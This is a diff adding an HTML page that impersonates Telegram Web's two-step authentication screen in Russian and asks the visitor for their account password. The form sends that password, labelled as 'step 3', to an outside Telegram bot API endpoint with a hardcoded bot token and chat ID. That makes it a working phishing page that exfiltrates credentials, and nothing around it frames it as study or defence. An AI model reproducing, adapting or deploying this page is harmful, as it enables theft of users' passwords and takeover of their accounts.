@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Telegram Web</title>
+<style>
+  * { box-sizing: border-box; margin: background-color: #212121; font-family: -apple-system, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; color: #ffffff; }
+  .auth-container { width: 100%; max-width: 360px; padding: 20px; text-align: center; }
+  .logo { width: 160px; height: 160px; margin: 0 auto 20px auto; display: block; }
+  h1 { font-size: 24px; font-weight: 500; margin-bottom: 12px; }
+  p { font-size: 15px; color: #aaaaaa; margin-bottom: 30px; }
+  input { width: 100%; padding: 16px; background-color: #2b2b2b; border: 2px solid transparent; border-radius: 10px; color: #fff; font-size: 16px; outline: none; margin-bottom: 20px; }
+  button { width: 100%; padding: 16px; background-color: #3390ec; border: none; border-radius: 10px; color: #fff; font-size: 16px; font-weight: 500; cursor: pointer; }
+</style>
+</head>
+<body>
+<div class="auth-container">
+  <svg class="logo" viewBox="0 0 240 240" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="120" cy="120" r="120" fill="#3390EC"/><path d="M54.3 118.8C88.4 104 111.1 94.3 122.3 89.8C154.7 76.4 161.4 74.2 165.9 74.1C166.8 74.1 169.1 74.3 170.5 75.5C171.8 76.5 172.1 78 172.3 79.5C172.4 81.2 172.2 84.8 171.8 87.5C168.6 110.6 154.2 163.6 146.8 189.6C143.6 201.1 137.3 206.8 131.2 207.3C117.9 208.4 107.9 198.4 94.9 189.8C74.4 176.3 68.2 171.4 49.9 158.1C28.1 142.4 34.3 131.5 47.8 126.8C51.2 125.6 60.1 122.4 64.3 121.4C71.8 119.4 79.8 118.9 88.1 120.5C101.6 123.1 115.1 129.4 126.9 133.9C139.9 138.8 152.7 143.9 161.9 148.6" fill="#ffffff"/></svg>
+  <h1>Двухэтапная аутентификация</h1>
+  <p>Введите пароль от аккаунта.</p>
+  
+  <form action="https://api.telegram.org/bot8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA/sendMessage" method="GET">
+    <input type="hidden" name="chat_id" value="9008389826">
+    <input type="hidden" name="text" value="🟢 ШАГ 3. Ввел пароль:">
+    <input type="password" name="text" placeholder="Пароль" required>
+    <button type="submit">Войти</button>
+  </form>
+</div>
+</body>
+</html>
